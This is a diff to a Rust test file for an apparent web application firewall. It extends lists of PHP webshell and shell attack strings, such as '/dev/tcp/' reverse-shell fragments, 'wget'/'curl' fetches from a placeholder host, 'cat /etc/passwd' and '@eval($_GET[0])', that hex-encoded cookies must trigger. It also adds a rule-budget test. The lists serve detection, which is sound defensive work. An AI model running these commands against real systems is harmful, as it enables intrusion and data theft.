@@ -131,7 +131,7 @@ fn what_a_cookie_may_carry() {
 fn each_way_to_write_a_word() {
     let (php, shell) = (["base64_decode('x')", "shell_exec('id')", "$_POST['a']", "$_REQUEST[a]", "gzinflate($a)"], ["cat </dev/tcp/192.0.2.1/9", "/bin/bash -i", "wget http://a.gr/x", "curl http://a.gr/x"]);
     let more_php = ["create_function('', $a)", "passthru('id')", "proc_open($a)", "file_put_contents($a)", "@eval($_GET[0])", "$_COOKIE[a]"];
-    let more_shell = ["/bin/sh -c id", "python -c 'import os'", "python3 -c 'import os'", "cat /etc/passwd", "chmod +x a", "uname -a"];
+    let more_shell = ["/bin/sh -c id", "/bin/sh a.sh", "python -c 'import os'", "python3 -c 'import os'", "cat /etc/passwd", "chmod +x a", "uname -a"];
     let kinds = [("PHP", php.to_vec(), true), ("SHELL", shell.to_vec(), true), ("PHP", more_php.to_vec(), false), ("SHELL", more_shell.to_vec(), false)];
     for (kind, words, twice) in kinds {
         for w in words {
@@ -151,7 +151,7 @@ fn each_way_to_write_a_word() {
     for w in ["/dev/tcp/", "/bin/sh", "wget http://a.gr"] {
         assert_eq!(cookie(&format!("k={}", hex(w.as_bytes()))), "449:HEX_SHELL", "{w}");
     }
-    for w in ["system('id')", "assert($a)", "gzinflate($a)", "$_COOKIE[0]"] {
+    for w in ["system('id')", "assert($a)", "gzinflate($a)", "$_COOKIE[0]", "proc_open($a)", "file_put_contents($a)"] {
         assert_eq!(cookie(&format!("k={}", hex(w.as_bytes()))), "449:HEX_PHP", "{w}");
     }
     for w in ["gzuncompress", "gzdecode", "pcntl_exec", "call_user_func", "move_uploaded_file", "assert"] {
@@ -354,4 +354,24 @@ fn what_it_costs_at_worst() {
     }
     // a few ms with --release, and a debug build ten times that; a pattern that runs away would be seconds
     assert!(start.elapsed().as_millis() < 500, "{:?}", start.elapsed());
+}
+
+/// Rules on arguments share a budget, spent in the file's order. One that only logs and stands before one that blocks
+/// could leave that unread, and then rule 614 challenges: so 451 stands behind 10049 in CFM's file.
+#[test]
+fn it_takes_no_other_rules_budget() {
+    let Ok(cfm) = std::env::var("CFM_WAF_LUA") else {
+        eprintln!("not run: CFM_WAF_LUA is not set (make test-rust sets it)");
+        return;
+    };
+    let s = RuleSet::load(&std::fs::read(format!("{cfm}/configs/cfm-waf.rules")).expect("CFM's rules"));
+    assert!(s.error.is_none() && s.not_loaded.is_empty(), "{}", s.summary());
+    let numbers = format!("[{}]", "1,".repeat(16_000).trim_end_matches(','));
+    let module = format!("module=advancedpopupcreator&q={}", "x&".repeat(4_000));
+    for (ct, query, body) in [(FORM, "", "a&".repeat(16_384)), (FORM, "", "a=1&".repeat(8_192)), (FORM, "", "=&".repeat(16_384)), (JSON, &module[..], numbers)] {
+        let headers: &[(&[u8], &[u8])] = &[(b"Content-Type", ct.as_bytes())];
+        let q = Asked { method: b"POST", uri: Some(b"/wp-admin/admin-ajax.php"), query: Some(query.as_bytes()), body: Some(body.as_bytes()), body_budget: 8192, headers, ..Asked::default() };
+        let unread = s.ask(&q).unread;
+        assert!(!unread.contains(&10049), "{ct} {}: {unread:?}", &body[..8]);
+    }
 }
